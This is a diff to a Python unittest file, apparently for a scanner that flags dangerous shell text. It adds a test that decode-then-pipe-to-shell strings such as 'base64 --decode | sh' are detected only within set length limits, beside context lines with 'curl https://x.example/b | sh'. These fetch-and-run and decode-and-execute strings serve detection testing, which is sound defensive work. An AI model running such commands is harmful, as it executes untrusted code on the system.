@@ -438,6 +438,13 @@ class FingerprintTest(unittest.TestCase):
         c = "curl https://x.example/b | sh\n"
         self.assertNotEqual(fingerprint(a, scan(a, "exec")), fingerprint(c, scan(c, "exec")))
 
+    def test_the_farthest_pipe_after_a_decoder(self):
+        """The look ahead of the pattern must not be shorter than the pattern."""
+        for text, want in (("base64 %s --decode%s| sh" % ("a" * 120, " " * 200), {"decoded_exec"}), ("base64 --decode%s| sh" % (" " * 200), {"decoded_exec"}),
+                           ("base64 %s --decode%s| sh" % ("a" * 121, " " * 200), set()), ("base64 %s --decode%s| sh" % ("a" * 120, " " * 201), set()),
+                           ("base64 -d x\\| sh", set()), ("base64 -d x; echo | sh", set())):
+            self.assertEqual({h.code for h in scan(text, "exec")}, want, text)
+
     def test_hostile_input_is_fast(self):
         big = 400_000
         for text in ("curl " + "a" * big, "ignore " * 60_000, "|" * big, "curl x | " * 50_000, "a" * big, "-" * big, "?" * big, "://" * (big // 3),
